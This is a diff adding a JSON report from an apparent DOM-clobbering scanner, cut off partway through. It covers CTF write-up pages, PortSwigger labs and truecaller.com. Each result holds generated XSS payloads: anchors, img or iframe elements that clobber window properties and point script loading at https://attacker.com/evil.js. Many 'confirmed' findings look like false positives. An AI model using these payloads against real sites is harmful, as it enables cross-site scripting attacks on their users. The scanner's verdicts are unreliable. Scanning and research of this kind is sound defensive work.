@@ -1,0 +1,1146 @@
+{
+  "summary": {
+    "total_scanned": 14,
+    "successful_scans": 14,
+    "error_count": 0,
+    "high_risk_count": 13,
+    "critical_count": 1,
+    "total_findings": 45,
+    "total_confirmed_patterns": 31,
+    "total_exploits": 29,
+    "total_scan_time": 42.38,
+    "average_scan_time": 3.03,
+    "high_risk_urls": [
+      "web.archive.org/web/20220524204523/https://blog.bi0s.in/2021/08/30/Web/Fword-CTF-2021-Shisui-Write-up/",
+      "sec.stealthcopter.com/intigriti-july-2024-ctf-challenge-memo/",
+      "lebr0nli.github.io/blog/security/fwordCTF2021/#shisui-web",
+      "ctftime.org/writeup/37463",
+      "www.securitum.com/insights.html",
+      "portswigger.net/web-security/dom-based/dom-clobbering/lab-dom-xss-exploiting-dom-clobbering",
+      "ctftime.org/writeup/23580",
+      "portswigger.net/web-security/dom-based/dom-clobbering/lab-dom-clobbering-attributes-to-bypass-html-filters",
+      "ctftime.org/writeup/32719",
+      "truecaller.com",
+      "blog.huli.tw/2021/01/23/en/dom-clobbering/",
+      "buer.haus/2024/02/23/go-go-xss-gadgets-chaining-a-dom-clobbering-exploit-in-the-wild/",
+      "gist.github.com/terjanq/e2198440c4fdfbdec43e921b600d4a1d#recaptcha-for-the-rescue"
+    ],
+    "critical_urls": [
+      "web.archive.org/web/20220524204523/https://blog.bi0s.in/2021/08/30/Web/Fword-CTF-2021-Shisui-Write-up/"
+    ],
+    "errors": [],
+    "recommendation": "CRITICAL: 1 URLs have confirmed DOM clobbering patterns. (31 total confirmed gadgets). Run TheHulk for exploit verification."
+  },
+  "results": [
+    {
+      "url": "web.archive.org/web/20220524204523/https://blog.bi0s.in/2021/08/30/Web/Fword-CTF-2021-Shisui-Write-up/",
+      "normalized_url": "https://web.archive.org/web/20220524204523/https://blog.bi0s.in/2021/08/30/Web/Fword-CTF-2021-Shisui-Write-up/",
+      "scan_level": "deep",
+      "timestamp": "2025-12-01T15:39:07.074923",
+      "duration_seconds": 13.8,
+      "risk_score": 110,
+      "risk_level": "HIGH",
+      "recommendation": "DEEP_ANALYSIS_RECOMMENDED",
+      "findings_count": 9,
+      "confirmed_patterns": 8,
+      "findings": [
+        {
+          "pattern": "windowConfig_to_scriptSrc",
+          "source": "window.getComputedStyle",
+          "sink": ".src =",
+          "source_line": 92,
+          "sink_line": 180,
+          "weight": 40,
+          "is_confirmed": true,
+          "cves": [],
+          "libraries": [
+            "etracker",
+            "analytics"
+          ],
+          "file": "https://archive.org/includes/athena.js"
+        },
+        {
+          "pattern": "windowConfig_to_scriptSrc",
+          "source": "window.XMLHttpRequest",
+          "sink": ".src=",
+          "source_line": 2,
+          "sink_line": 2,
+          "weight": 40,
+          "is_confirmed": true,
+          "cves": [],
+          "libraries": [
+            "etracker",
+            "analytics"
+          ],
+          "file": "https://web-static.archive.org/_static/js/bundle-playback.js?v=Hk4-lkW3"
+        },
+        {
+          "pattern": "windowConfig_to_scriptSrc",
+          "source": "window.Proxy",
+          "sink": ".src=",
+          "source_line": 21,
+          "sink_line": 21,
+          "weight": 40,
+          "is_confirmed": true,
+          "cves": [],
+          "libraries": [
+            "etracker",
+            "analytics"
+          ],
+          "file": "https://web-static.archive.org/_static/js/wombat.js?v=txqj7nKC"
+        },
+        {
+          "pattern": "currentScript_to_scriptSrc",
+          "source": "document.currentScript",
+          "sink": ".src=",
+          "source_line": 1,
+          "sink_line": 1,
+          "weight": 50,
+          "is_confirmed": true,
+          "cves": [
+            "CVE-2024-43788",
+            "CVE-2024-45812"
+          ],
+          "libraries": [
+            "webpack",
+            "vite",
+            "parcel"
+          ],
+          "file": "https://web-static.archive.org/_static/js/ruffle/ruffle.js"
+        },
+        {
+          "pattern": "windowConfig_to_scriptSrc",
+          "source": "window.setTimeout",
+          "sink": ".src=",
+          "source_line": 1,
+          "sink_line": 1,
+          "weight": 40,
+          "is_confirmed": true,
+          "cves": [],
+          "libraries": [
+            "etracker",
+            "analytics"
+          ],
+          "file": "https://web-static.archive.org/_static/js/ruffle/ruffle.js"
+        },
+        {
+          "pattern": "getElementById_innerHTML",
+          "source": "getElementById(\"dynamic-styles\")",
+          "sink": ".innerHTML=",
+          "source_line": 1,
+          "sink_line": 1,
+          "weight": 15,
+          "is_confirmed": false,
+          "file": "https://web-static.archive.org/_static/js/ruffle/ruffle.js"
+        },
+        {
+          "pattern": "scripts_to_eval",
+          "source": "document.scripts",
+          "sink": "function(",
+          "source_line": 10,
+          "sink_line": 1,
+          "weight": 45,
+          "is_confirmed": true,
+          "cves": [],
+          "libraries": [
+            "google-api-client"
+          ],
+          "file": "https://web.archive.org/web/20220524204523js_/https://blog.bi0s.in/cdn-cgi/scripts/5c5dd728/cloudflare-static/email-decode.min.js"
+        },
+        {
+          "pattern": "scripts_to_eval",
+          "source": "document.scripts",
+          "sink": "function(",
+          "source_line": 10,
+          "sink_line": 1,
+          "weight": 45,
+          "is_confirmed": true,
+          "cves": [],
+          "libraries": [
+            "google-api-client"
+          ],
+          "file": "https://web.archive.org/web/20220524204523js_/https://blog.bi0s.in/cdn-cgi/scripts/5c5dd728/cloudflare-static/email-decode.min.js"
+        },
+        {
+          "pattern": "windowConfig_to_scriptSrc",
+          "source": "window.top",
+          "sink": ".src=",
+          "source_line": 10,
+          "sink_line": 10,
+          "weight": 40,
+          "is_confirmed": true,
+          "cves": [],
+          "libraries": [
+            "etracker",
+            "analytics"
+          ],
+          "file": "https://web.archive.org/web/20220524204523js_/https://blog.bi0s.in/libs/others/busuanzi.pure.mini.js"
+        }
+      ],
+      "exploits": [
+        {
+          "html": "<a id=\"getComputedStyle\"></a><a id=\"getComputedStyle\" name=\"url\" href=\"https://attacker.com/evil.js\"></a>",
+          "type": "XSS",
+          "description": "Clobber window.getComputedStyle",
+          "confidence": 0.85
+        },
+        {
+          "html": "<a id=\"XMLHttpRequest\"></a><a id=\"XMLHttpRequest\" name=\"url\" href=\"https://attacker.com/evil.js\"></a>",
+          "type": "XSS",
+          "description": "Clobber window.XMLHttpRequest",
+          "confidence": 0.85
+        },
+        {
+          "html": "<a id=\"Proxy\"></a><a id=\"Proxy\" name=\"url\" href=\"https://attacker.com/evil.js\"></a>",
+          "type": "XSS",
+          "description": "Clobber window.Proxy",
+          "confidence": 0.85
+        },
+        {
+          "html": "<img name=\"currentScript\" src=\"https://attacker.com/evil.js\" />",
+          "type": "XSS",
+          "description": "Clobber document.currentScript",
+          "confidence": 0.95
+        },
+        {
+          "html": "<a id=\"setTimeout\"></a><a id=\"setTimeout\" name=\"url\" href=\"https://attacker.com/evil.js\"></a>",
+          "type": "XSS",
+          "description": "Clobber window.setTimeout",
+          "confidence": 0.85
+        },
+        {
+          "html": "<iframe name=\"scripts\" src=\"https://attacker.com/evil.js\"></iframe>",
+          "type": "XSS",
+          "description": "Clobber document.scripts collection",
+          "confidence": 0.9
+        },
+        {
+          "html": "<a id=\"top\"></a><a id=\"top\" name=\"url\" href=\"https://attacker.com/evil.js\"></a>",
+          "type": "XSS",
+          "description": "Clobber window.top",
+          "confidence": 0.85
+        }
+      ],
+      "deep_scan_needed": true,
+      "deep_scan_result": {
+        "status": "integration_pending",
+        "hulk_path": "../TheHulk",
+        "message": "Use TheHulk directly for confirmed deep analysis"
+      },
+      "error": null,
+      "error_type": null
+    },
+    {
+      "url": "sec.stealthcopter.com/intigriti-july-2024-ctf-challenge-memo/",
+      "normalized_url": "https://sec.stealthcopter.com/intigriti-july-2024-ctf-challenge-memo/",
+      "scan_level": "deep",
+      "timestamp": "2025-12-01T15:38:53.272403",
+      "duration_seconds": 1.74,
+      "risk_score": 50,
+      "risk_level": "MEDIUM",
+      "recommendation": "MANUAL_REVIEW",
+      "findings_count": 3,
+      "confirmed_patterns": 1,
+      "findings": [
+        {
+          "pattern": "scripts_to_eval",
+          "source": "document.scripts",
+          "sink": "function(",
+          "source_line": 1,
+          "sink_line": 1,
+          "weight": 45,
+          "is_confirmed": true,
+          "cves": [],
+          "libraries": [
+            "google-api-client"
+          ],
+          "file": "https://sec.stealthcopter.com/cdn-cgi/scripts/5c5dd728/cloudflare-static/email-decode.min.js"
+        },
+        {
+          "pattern": "getElementById_innerHTML",
+          "source": "getElementById(\"fit-vids-style\")",
+          "sink": ".innerHTML=",
+          "source_line": 1,
+          "sink_line": 1,
+          "weight": 15,
+          "is_confirmed": false,
+          "file": "https://sec.stealthcopter.com/built/casper.js"
+        },
+        {
+          "pattern": "getElementById_innerHTML",
+          "source": "getElementById('lightbox')",
+          "sink": ".innerHTML =",
+          "source_line": 23,
+          "sink_line": 23,
+          "weight": 15,
+          "is_confirmed": false,
+          "file": "https://sec.stealthcopter.com/js/lightbox.js"
+        }
+      ],
+      "exploits": [
+        {
+          "html": "<iframe name=\"scripts\" src=\"https://attacker.com/evil.js\"></iframe>",
+          "type": "XSS",
+          "description": "Clobber document.scripts collection",
+          "confidence": 0.9
+        }
+      ],
+      "deep_scan_needed": true,
+      "deep_scan_result": {
+        "status": "integration_pending",
+        "hulk_path": "../TheHulk",
+        "message": "Use TheHulk directly for confirmed deep analysis"
+      },
+      "error": null,
+      "error_type": null
+    },
+    {
+      "url": "lebr0nli.github.io/blog/security/fwordCTF2021/#shisui-web",
+      "normalized_url": "https://lebr0nli.github.io/blog/security/fwordCTF2021/#shisui-web",
+      "scan_level": "deep",
+      "timestamp": "2025-12-01T15:38:54.073972",
+      "duration_seconds": 0.87,
+      "risk_score": 50,
+      "risk_level": "MEDIUM",
+      "recommendation": "MANUAL_REVIEW",
+      "findings_count": 2,
+      "confirmed_patterns": 1,
+      "findings": [
+        {
+          "pattern": "windowConfig_to_scriptSrc",
+          "source": "window.jQuery",
+          "sink": ".src=",
+          "source_line": 6,
+          "sink_line": 6,
+          "weight": 40,
+          "is_confirmed": true,
+          "cves": [],
+          "libraries": [
+            "etracker",
+            "analytics"
+          ],
+          "file": "https://lebr0nli.github.io/blog/assets/js/main.min.js"
+        },
+        {
+          "pattern": "getElementById_innerHTML",
+          "source": "getElementById(\"fit-vids-style\")",
+          "sink": ".innerHTML=",
+          "source_line": 6,
+          "sink_line": 6,
+          "weight": 15,
+          "is_confirmed": false,
+          "file": "https://lebr0nli.github.io/blog/assets/js/main.min.js"
+        }
+      ],
+      "exploits": [
+        {
+          "html": "<a id=\"jQuery\"></a><a id=\"jQuery\" name=\"url\" href=\"https://attacker.com/evil.js\"></a>",
+          "type": "XSS",
+          "description": "Clobber window.jQuery",
+          "confidence": 0.85
+        }
+      ],
+      "deep_scan_needed": true,
+      "deep_scan_result": {
+        "status": "integration_pending",
+        "hulk_path": "../TheHulk",
+        "message": "Use TheHulk directly for confirmed deep analysis"
+      },
+      "error": null,
+      "error_type": null
+    },
+    {
+      "url": "ctftime.org/writeup/37463",
+      "normalized_url": "https://ctftime.org/writeup/37463",
+      "scan_level": "deep",
+      "timestamp": "2025-12-01T15:38:56.149216",
+      "duration_seconds": 2.62,
+      "risk_score": 50,
+      "risk_level": "MEDIUM",
+      "recommendation": "MANUAL_REVIEW",
+      "findings_count": 5,
+      "confirmed_patterns": 3,
+      "findings": [
+        {
+          "pattern": "getElementById_innerHTML",
+          "source": "getElementById('id_description')",
+          "sink": ".innerHTML =",
+          "source_line": 29,
+          "sink_line": 29,
+          "weight": 15,
+          "is_confirmed": false,
+          "file": "https://ctftime.org/writeup/37463#inline-3"
+        },
+        {
+          "pattern": "windowConfig_to_scriptSrc",
+          "source": "Window.document",
+          "sink": ".src=",
+          "source_line": 4,
+          "sink_line": 5,
+          "weight": 40,
+          "is_confirmed": true,
+          "cves": [],
+          "libraries": [
+            "etracker",
+            "analytics"
+          ],
+          "file": "https://ctftime.org/static/js/jquery.min.js"
+        },
+        {
+          "pattern": "windowConfig_to_scriptSrc",
+          "source": "window.MathJax",
+          "sink": ".src=",
+          "source_line": 19,
+          "sink_line": 19,
+          "weight": 40,
+          "is_confirmed": true,
+          "cves": [],
+          "libraries": [
+            "etracker",
+            "analytics"
+          ],
+          "file": "https://cdnjs.cloudflare.com/ajax/libs/mathjax/2.7.7/MathJax.js?config=TeX-AMS-MML_HTMLorMML"
+        },
+        {
+          "pattern": "getElementById_innerHTML",
+          "source": "getElementById(\"MathJax_Message\")",
+          "sink": ".innerHTML=",
+          "source_line": 19,
+          "sink_line": 19,
+          "weight": 15,
+          "is_confirmed": false,
+          "file": "https://cdnjs.cloudflare.com/ajax/libs/mathjax/2.7.7/MathJax.js?config=TeX-AMS-MML_HTMLorMML"
+        },
+        {
+          "pattern": "windowConfig_to_scriptSrc",
+          "source": "window.navigator",
+          "sink": ".src=",
+          "source_line": 1,
+          "sink_line": 1,
+          "weight": 40,
+          "is_confirmed": true,
+          "cves": [],
+          "libraries": [
+            "etracker",
+            "analytics"
+          ],
+          "file": "https://ctftime.org/static/js/cookieconsent.min.js"
+        }
+      ],
+      "exploits": [
+        {
+          "html": "<a id=\"config\"></a><a id=\"config\" name=\"url\" href=\"https://attacker.com/evil.js\"></a>",
+          "type": "XSS",
+          "description": "Clobber window.config",
+          "confidence": 0.85
+        },
+        {
+          "html": "<a id=\"MathJax\"></a><a id=\"MathJax\" name=\"url\" href=\"https://attacker.com/evil.js\"></a>",
+          "type": "XSS",
+          "description": "Clobber window.MathJax",
+          "confidence": 0.85
+        },
+        {
+          "html": "<a id=\"navigator\"></a><a id=\"navigator\" name=\"url\" href=\"https://attacker.com/evil.js\"></a>",
+          "type": "XSS",
+          "description": "Clobber window.navigator",
+          "confidence": 0.85
+        }
+      ],
+      "deep_scan_needed": true,
+      "deep_scan_result": {
+        "status": "integration_pending",
+        "hulk_path": "../TheHulk",
+        "message": "Use TheHulk directly for confirmed deep analysis"
+      },
+      "error": null,
+      "error_type": null
+    },
+    {
+      "url": "www.securitum.com/insights.html",
+      "normalized_url": "https://www.securitum.com/insights.html",
+      "scan_level": "deep",
+      "timestamp": "2025-12-01T15:38:56.991506",
+      "duration_seconds": 5.46,
+      "risk_score": 50,
+      "risk_level": "MEDIUM",
+      "recommendation": "MANUAL_REVIEW",
+      "findings_count": 2,
+      "confirmed_patterns": 1,
+      "findings": [
+        {
+          "pattern": "windowConfig_to_scriptSrc",
+          "source": "window.navigator",
+          "sink": ".src=",
+          "source_line": 5,
+          "sink_line": 5,
+          "weight": 40,
+          "is_confirmed": true,
+          "cves": [],
+          "libraries": [
+            "etracker",
+            "analytics"
+          ],
+          "file": "https://cdn.jsdelivr.net/npm/apexcharts"
+        },
+        {
+          "pattern": "getElementById_innerHTML",
+          "source": "getElementById(\"apexcharts-css\")",
+          "sink": ".innerHTML=",
+          "source_line": 37,
+          "sink_line": 5,
+          "weight": 15,
+          "is_confirmed": false,
+          "file": "https://cdn.jsdelivr.net/npm/apexcharts"
+        }
+      ],
+      "exploits": [
+        {
+          "html": "<a id=\"navigator\"></a><a id=\"navigator\" name=\"url\" href=\"https://attacker.com/evil.js\"></a>",
+          "type": "XSS",
+          "description": "Clobber window.navigator",
+          "confidence": 0.85
+        }
+      ],
+      "deep_scan_needed": true,
+      "deep_scan_result": {
+        "status": "integration_pending",
+        "hulk_path": "../TheHulk",
+        "message": "Use TheHulk directly for confirmed deep analysis"
+      },
+      "error": null,
+      "error_type": null
+    },
+    {
+      "url": "portswigger.net/web-security/dom-based/dom-clobbering/lab-dom-xss-exploiting-dom-clobbering",
+      "normalized_url": "https://portswigger.net/web-security/dom-based/dom-clobbering/lab-dom-xss-exploiting-dom-clobbering",
+      "scan_level": "deep",
+      "timestamp": "2025-12-01T15:38:58.108468",
+      "duration_seconds": 1.12,
+      "risk_score": 50,
+      "risk_level": "MEDIUM",
+      "recommendation": "MANUAL_REVIEW",
+      "findings_count": 3,
+      "confirmed_patterns": 2,
+      "findings": [
+        {
+          "pattern": "windowConfig_to_scriptSrc",
+          "source": "window.attachEvent",
+          "sink": ".src =",
+          "source_line": 15,
+          "sink_line": 10,
+          "weight": 40,
+          "is_confirmed": true,
+          "cves": [],
+          "libraries": [
+            "etracker",
+            "analytics"
+          ],
+          "file": "https://portswigger.net/web-security/dom-based/dom-clobbering/lab-dom-xss-exploiting-dom-clobbering#inline-1"
+        },
+        {
+          "pattern": "windowConfig_to_scriptSrc",
+          "source": "window._",
+          "sink": ".src=",
+          "source_line": 1,
+          "sink_line": 1,
+          "weight": 40,
+          "is_confirmed": true,
+          "cves": [],
+          "libraries": [
+            "etracker",
+            "analytics"
+          ],
+          "file": "https://portswigger.net/bundles/static-content/public/scripts/main.js?v=iXVGVyBRJrFKkUEv07QYqIAOdcI"
+        },
+        {
+          "pattern": "getElementById_innerHTML",
+          "source": "getElementById(\"open-progress\")",
+          "sink": ".innerHTML=",
+          "source_line": 1,
+          "sink_line": 1,
+          "weight": 15,
+          "is_confirmed": false,
+          "file": "https://portswigger.net/bundles/static-content/public/scripts/main.js?v=iXVGVyBRJrFKkUEv07QYqIAOdcI"
+        }
+      ],
+      "exploits": [
+        {
+          "html": "<a id=\"attachEvent\"></a><a id=\"attachEvent\" name=\"url\" href=\"https://attacker.com/evil.js\"></a>",
+          "type": "XSS",
+          "description": "Clobber window.attachEvent",
+          "confidence": 0.85
+        },
+        {
+          "html": "<a id=\"_\"></a><a id=\"_\" name=\"url\" href=\"https://attacker.com/evil.js\"></a>",
+          "type": "XSS",
+          "description": "Clobber window._",
+          "confidence": 0.85
+        }
+      ],
+      "deep_scan_needed": true,
+      "deep_scan_result": {
+        "status": "integration_pending",
+        "hulk_path": "../TheHulk",
+        "message": "Use TheHulk directly for confirmed deep analysis"
+      },
+      "error": null,
+      "error_type": null
+    },
+    {
+      "url": "ctftime.org/writeup/23580",
+      "normalized_url": "https://ctftime.org/writeup/23580",
+      "scan_level": "deep",
+      "timestamp": "2025-12-01T15:38:58.891533",
+      "duration_seconds": 2.74,
+      "risk_score": 50,
+      "risk_level": "MEDIUM",
+      "recommendation": "MANUAL_REVIEW",
+      "findings_count": 5,
+      "confirmed_patterns": 3,
+      "findings": [
+        {
+          "pattern": "getElementById_innerHTML",
+          "source": "getElementById('id_description')",
+          "sink": ".innerHTML =",
+          "source_line": 29,
+          "sink_line": 29,
+          "weight": 15,
+          "is_confirmed": false,
+          "file": "https://ctftime.org/writeup/23580#inline-3"
+        },
+        {
+          "pattern": "windowConfig_to_scriptSrc",
+          "source": "Window.document",
+          "sink": ".src=",
+          "source_line": 4,
+          "sink_line": 5,
+          "weight": 40,
+          "is_confirmed": true,
+          "cves": [],
+          "libraries": [
+            "etracker",
+            "analytics"
+          ],
+          "file": "https://ctftime.org/static/js/jquery.min.js"
+        },
+        {
+          "pattern": "windowConfig_to_scriptSrc",
+          "source": "window.MathJax",
+          "sink": ".src=",
+          "source_line": 19,
+          "sink_line": 19,
+          "weight": 40,
+          "is_confirmed": true,
+          "cves": [],
+          "libraries": [
+            "etracker",
+            "analytics"
+          ],
+          "file": "https://cdnjs.cloudflare.com/ajax/libs/mathjax/2.7.7/MathJax.js?config=TeX-AMS-MML_HTMLorMML"
+        },
+        {
+          "pattern": "getElementById_innerHTML",
+          "source": "getElementById(\"MathJax_Message\")",
+          "sink": ".innerHTML=",
+          "source_line": 19,
+          "sink_line": 19,
+          "weight": 15,
+          "is_confirmed": false,
+          "file": "https://cdnjs.cloudflare.com/ajax/libs/mathjax/2.7.7/MathJax.js?config=TeX-AMS-MML_HTMLorMML"
+        },
+        {
+          "pattern": "windowConfig_to_scriptSrc",
+          "source": "window.navigator",
+          "sink": ".src=",
+          "source_line": 1,
+          "sink_line": 1,
+          "weight": 40,
+          "is_confirmed": true,
+          "cves": [],
+          "libraries": [
+            "etracker",
+            "analytics"
+          ],
+          "file": "https://ctftime.org/static/js/cookieconsent.min.js"
+        }
+      ],
+      "exploits": [
+        {
+          "html": "<a id=\"config\"></a><a id=\"config\" name=\"url\" href=\"https://attacker.com/evil.js\"></a>",
+          "type": "XSS",
+          "description": "Clobber window.config",
+          "confidence": 0.85
+        },
+        {
+          "html": "<a id=\"MathJax\"></a><a id=\"MathJax\" name=\"url\" href=\"https://attacker.com/evil.js\"></a>",
+          "type": "XSS",
+          "description": "Clobber window.MathJax",
+          "confidence": 0.85
+        },
+        {
+          "html": "<a id=\"navigator\"></a><a id=\"navigator\" name=\"url\" href=\"https://attacker.com/evil.js\"></a>",
+          "type": "XSS",
+          "description": "Clobber window.navigator",
+          "confidence": 0.85
+        }
+      ],
+      "deep_scan_needed": true,
+      "deep_scan_result": {
+        "status": "integration_pending",
+        "hulk_path": "../TheHulk",
+        "message": "Use TheHulk directly for confirmed deep analysis"
+      },
+      "error": null,
+      "error_type": null
+    },
+    {
+      "url": "portswigger.net/web-security/dom-based/dom-clobbering/lab-dom-clobbering-attributes-to-bypass-html-filters",
+      "normalized_url": "https://portswigger.net/web-security/dom-based/dom-clobbering/lab-dom-clobbering-attributes-to-bypass-html-filters",
+      "scan_level": "deep",
+      "timestamp": "2025-12-01T15:38:59.237082",
+      "duration_seconds": 1.11,
+      "risk_score": 50,
+      "risk_level": "MEDIUM",
+      "recommendation": "MANUAL_REVIEW",
+      "findings_count": 3,
+      "confirmed_patterns": 2,
+      "findings": [
+        {
+          "pattern": "windowConfig_to_scriptSrc",
+          "source": "window.attachEvent",
+          "sink": ".src =",
+          "source_line": 15,
+          "sink_line": 10,
+          "weight": 40,
+          "is_confirmed": true,
+          "cves": [],
+          "libraries": [
+            "etracker",
+            "analytics"
+          ],
+          "file": "https://portswigger.net/web-security/dom-based/dom-clobbering/lab-dom-clobbering-attributes-to-bypass-html-filters#inline-1"
+        },
+        {
+          "pattern": "windowConfig_to_scriptSrc",
+          "source": "window._",
+          "sink": ".src=",
+          "source_line": 1,
+          "sink_line": 1,
+          "weight": 40,
+          "is_confirmed": true,
+          "cves": [],
+          "libraries": [
+            "etracker",
+            "analytics"
+          ],
+          "file": "https://portswigger.net/bundles/static-content/public/scripts/main.js?v=iXVGVyBRJrFKkUEv07QYqIAOdcI"
+        },
+        {
+          "pattern": "getElementById_innerHTML",
+          "source": "getElementById(\"open-progress\")",
+          "sink": ".innerHTML=",
+          "source_line": 1,
+          "sink_line": 1,
+          "weight": 15,
+          "is_confirmed": false,
+          "file": "https://portswigger.net/bundles/static-content/public/scripts/main.js?v=iXVGVyBRJrFKkUEv07QYqIAOdcI"
+        }
+      ],
+      "exploits": [
+        {
+          "html": "<a id=\"attachEvent\"></a><a id=\"attachEvent\" name=\"url\" href=\"https://attacker.com/evil.js\"></a>",
+          "type": "XSS",
+          "description": "Clobber window.attachEvent",
+          "confidence": 0.85
+        },
+        {
+          "html": "<a id=\"_\"></a><a id=\"_\" name=\"url\" href=\"https://attacker.com/evil.js\"></a>",
+          "type": "XSS",
+          "description": "Clobber window._",
+          "confidence": 0.85
+        }
+      ],
+      "deep_scan_needed": true,
+      "deep_scan_result": {
+        "status": "integration_pending",
+        "hulk_path": "../TheHulk",
+        "message": "Use TheHulk directly for confirmed deep analysis"
+      },
+      "error": null,
+      "error_type": null
+    },
+    {
+      "url": "ctftime.org/writeup/32719",
+      "normalized_url": "https://ctftime.org/writeup/32719",
+      "scan_level": "deep",
+      "timestamp": "2025-12-01T15:38:59.480143",
+      "duration_seconds": 3.15,
+      "risk_score": 50,
+      "risk_level": "MEDIUM",
+      "recommendation": "MANUAL_REVIEW",
+      "findings_count": 5,
+      "confirmed_patterns": 3,
+      "findings": [
+        {
+          "pattern": "getElementById_innerHTML",
+          "source": "getElementById('id_description')",
+          "sink": ".innerHTML =",
+          "source_line": 29,
+          "sink_line": 29,
+          "weight": 15,
+          "is_confirmed": false,
+          "file": "https://ctftime.org/writeup/32719#inline-3"
+        },
+        {
+          "pattern": "windowConfig_to_scriptSrc",
+          "source": "Window.document",
+          "sink": ".src=",
+          "source_line": 4,
+          "sink_line": 5,
+          "weight": 40,
+          "is_confirmed": true,
+          "cves": [],
+          "libraries": [
+            "etracker",
+            "analytics"
+          ],
+          "file": "https://ctftime.org/static/js/jquery.min.js"
+        },
+        {
+          "pattern": "windowConfig_to_scriptSrc",
+          "source": "window.MathJax",
+          "sink": ".src=",
+          "source_line": 19,
+          "sink_line": 19,
+          "weight": 40,
+          "is_confirmed": true,
+          "cves": [],
+          "libraries": [
+            "etracker",
+            "analytics"
+          ],
+          "file": "https://cdnjs.cloudflare.com/ajax/libs/mathjax/2.7.7/MathJax.js?config=TeX-AMS-MML_HTMLorMML"
+        },
+        {
+          "pattern": "getElementById_innerHTML",
+          "source": "getElementById(\"MathJax_Message\")",
+          "sink": ".innerHTML=",
+          "source_line": 19,
+          "sink_line": 19,
+          "weight": 15,
+          "is_confirmed": false,
+          "file": "https://cdnjs.cloudflare.com/ajax/libs/mathjax/2.7.7/MathJax.js?config=TeX-AMS-MML_HTMLorMML"
+        },
+        {
+          "pattern": "windowConfig_to_scriptSrc",
+          "source": "window.navigator",
+          "sink": ".src=",
+          "source_line": 1,
+          "sink_line": 1,
+          "weight": 40,
+          "is_confirmed": true,
+          "cves": [],
+          "libraries": [
+            "etracker",
+            "analytics"
+          ],
+          "file": "https://ctftime.org/static/js/cookieconsent.min.js"
+        }
+      ],
+      "exploits": [
+        {
+          "html": "<a id=\"config\"></a><a id=\"config\" name=\"url\" href=\"https://attacker.com/evil.js\"></a>",
+          "type": "XSS",
+          "description": "Clobber window.config",
+          "confidence": 0.85
+        },
+        {
+          "html": "<a id=\"MathJax\"></a><a id=\"MathJax\" name=\"url\" href=\"https://attacker.com/evil.js\"></a>",
+          "type": "XSS",
+          "description": "Clobber window.MathJax",
+          "confidence": 0.85
+        },
+        {
+          "html": "<a id=\"navigator\"></a><a id=\"navigator\" name=\"url\" href=\"https://attacker.com/evil.js\"></a>",
+          "type": "XSS",
+          "description": "Clobber window.navigator",
+          "confidence": 0.85
+        }
+      ],
+      "deep_scan_needed": true,
+      "deep_scan_result": {
+        "status": "integration_pending",
+        "hulk_path": "../TheHulk",
+        "message": "Use TheHulk directly for confirmed deep analysis"
+      },
+      "error": null,
+      "error_type": null
+    },
+    {
+      "url": "truecaller.com",
+      "normalized_url": "https://truecaller.com",
+      "scan_level": "deep",
+      "timestamp": "2025-12-01T15:39:02.738480",
+      "duration_seconds": 3.84,
+      "risk_score": 50,
+      "risk_level": "MEDIUM",
+      "recommendation": "MANUAL_REVIEW",
+      "findings_count": 3,
+      "confirmed_patterns": 2,
+      "findings": [
+        {
+          "pattern": "windowConfig_to_scriptSrc",
+          "source": "Window.postMessage",
+          "sink": ".src =",
+          "source_line": 18,
+          "sink_line": 65,
+          "weight": 40,
+          "is_confirmed": true,
+          "cves": [],
+          "libraries": [
+            "etracker",
+            "analytics"
+          ],
+          "file": "https://cookies.truecaller.com/consent/0a9epvtjfcy4eydvjus21qjogznoq4f7/consent.js"
+        },
+        {
+          "pattern": "windowConfig_to_scriptSrc",
+          "source": "window.trustedTypes",
+          "sink": ".src=",
+          "source_line": 19,
+          "sink_line": 29,
+          "weight": 40,
+          "is_confirmed": true,
+          "cves": [],
+          "libraries": [
+            "etracker",
+            "analytics"
+          ],
+          "file": "https://truecaller.com/_nuxt/D5QT4c0v.js"
+        },
+        {
+          "pattern": "getElementById_innerHTML",
+          "source": "getElementById(\"__NUXT_DATA__\")",
+          "sink": ".innerHTML=",
+          "source_line": 32,
+          "sink_line": 15,
+          "weight": 15,
+          "is_confirmed": false,
+          "file": "https://truecaller.com/_nuxt/D5QT4c0v.js"
+        }
+      ],
+      "exploits": [
+        {
+          "html": "<a id=\"config\"></a><a id=\"config\" name=\"url\" href=\"https://attacker.com/evil.js\"></a>",
+          "type": "XSS",
+          "description": "Clobber window.config",
+          "confidence": 0.85
+        },
+        {
+          "html": "<a id=\"trustedTypes\"></a><a id=\"trustedTypes\" name=\"url\" href=\"https://attacker.com/evil.js\"></a>",
+          "type": "XSS",
+          "description": "Clobber window.trustedTypes",
+          "confidence": 0.85
+        }
+      ],
+      "deep_scan_needed": true,
+      "deep_scan_result": {
+        "status": "integration_pending",
+        "hulk_path": "../TheHulk",
+        "message": "Use TheHulk directly for confirmed deep analysis"
+      },
+      "error": null,
+      "error_type": null
+    },
+    {
+      "url": "blog.huli.tw/2021/01/23/en/dom-clobbering/",
+      "normalized_url": "https://blog.huli.tw/2021/01/23/en/dom-clobbering/",
+      "scan_level": "deep",
+      "timestamp": "2025-12-01T15:38:53.205180",
+      "duration_seconds": 1.67,
+      "risk_score": 40,
+      "risk_level": "MEDIUM",
+      "recommendation": "MANUAL_REVIEW",
+      "findings_count": 1,
+      "confirmed_patterns": 1,
+      "findings": [
+        {
+          "pattern": "windowConfig_to_scriptSrc",
+          "source": "window.history",
+          "sink": ".src=",
+          "source_line": 220,
+          "sink_line": 222,
+          "weight": 40,
+          "is_confirmed": true,
+          "cves": [],
+          "libraries": [
+            "etracker",
+            "analytics"
+          ],
+          "file": "https://www.googletagmanager.com/gtag/js?id=G-1393J2EVCZ"
+        }
+      ],
+      "exploits": [
+        {
+          "html": "<a id=\"history\"></a><a id=\"history\" name=\"url\" href=\"https://attacker.com/evil.js\"></a>",
+          "type": "XSS",
+          "description": "Clobber window.history",
+          "confidence": 0.85
+        }
+      ],
+      "deep_scan_needed": true,
+      "deep_scan_result": {
+        "status": "integration_pending",
+        "hulk_path": "../TheHulk",
+        "message": "Use TheHulk directly for confirmed deep analysis"
+      },
+      "error": null,
+      "error_type": null
+    },
+    {
+      "url": "buer.haus/2024/02/23/go-go-xss-gadgets-chaining-a-dom-clobbering-exploit-in-the-wild/",
+      "normalized_url": "https://buer.haus/2024/02/23/go-go-xss-gadgets-chaining-a-dom-clobbering-exploit-in-the-wild/",
+      "scan_level": "deep",
+      "timestamp": "2025-12-01T15:38:53.532774",
+      "duration_seconds": 2.0,
+      "risk_score": 40,
+      "risk_level": "MEDIUM",
+      "recommendation": "MANUAL_REVIEW",
